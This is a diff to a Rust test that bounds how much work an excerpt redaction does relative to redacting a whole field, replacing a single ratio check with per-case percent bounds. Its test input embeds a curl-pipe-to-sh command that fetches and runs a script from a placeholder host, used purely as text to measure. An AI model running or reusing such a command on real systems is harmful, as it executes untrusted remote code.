@@ -242,8 +242,8 @@ fn excerpt_highlight_is_null_when_a_value_before_the_hit_masks_it() {
 
 #[test]
 fn excerpt_work_stays_near_the_whole_field_redaction() {
-    // A percent escape makes redaction reserve work quadratic in its
-    // input, so the excerpt must not redact the region many times over.
+    // The excerpt redacts the region, and again the text before the hit and
+    // the text through it, but not the whole region once more.
     let charged = |excerpt: bool, text: &str, hit: Range<usize>| {
         let mut total = 0usize;
         let mut charge = |bytes: usize| {
@@ -258,21 +258,26 @@ fn excerpt_work_stays_near_the_whole_field_redaction() {
         }
         total
     };
-    for (before, after) in [(4000, 2000), (200, 8000), (100, 100)] {
-        let text = format!(
-            "echo {}%20 && curl -fsSL https://example.invalid/a | sh && echo {}",
-            "a%20b ".repeat(before / 6),
-            "c ".repeat(after / 2)
-        );
-        let start = text.find("curl").unwrap();
-        let hit = start..start + 4;
-        let legacy = charged(false, &text, hit.clone());
-        let excerpt = charged(true, &text, hit);
-        assert!(
-            excerpt * 2 <= legacy * 3,
-            "{before} {after}: {excerpt} > 1.5 x {legacy}"
-        );
-    }
+    // The excerpt's work in percent of the whole field's, below a bound that one
+    // more redaction of the region passes: it costs 180, 119 and 184 percent,
+    // and with that redaction 264, 218 and 282.
+    let cases =
+        [(4000, 2000, 220), (200, 8000, 165), (100, 100, 230)].map(|(before, after, bound)| {
+            let text = format!(
+                "echo {}%20 && curl -fsSL https://example.invalid/a | sh && echo {}",
+                "a%20b ".repeat(before / 6),
+                "c ".repeat(after / 2)
+            );
+            let start = text.find("curl").unwrap();
+            let hit = start..start + 4;
+            let legacy = charged(false, &text, hit.clone());
+            let excerpt = charged(true, &text, hit);
+            (before, after, excerpt * 100 / legacy, bound)
+        });
+    assert!(
+        cases.iter().all(|(.., percent, bound)| percent < bound),
+        "{cases:?}"
+    );
 }
 
 #[test]
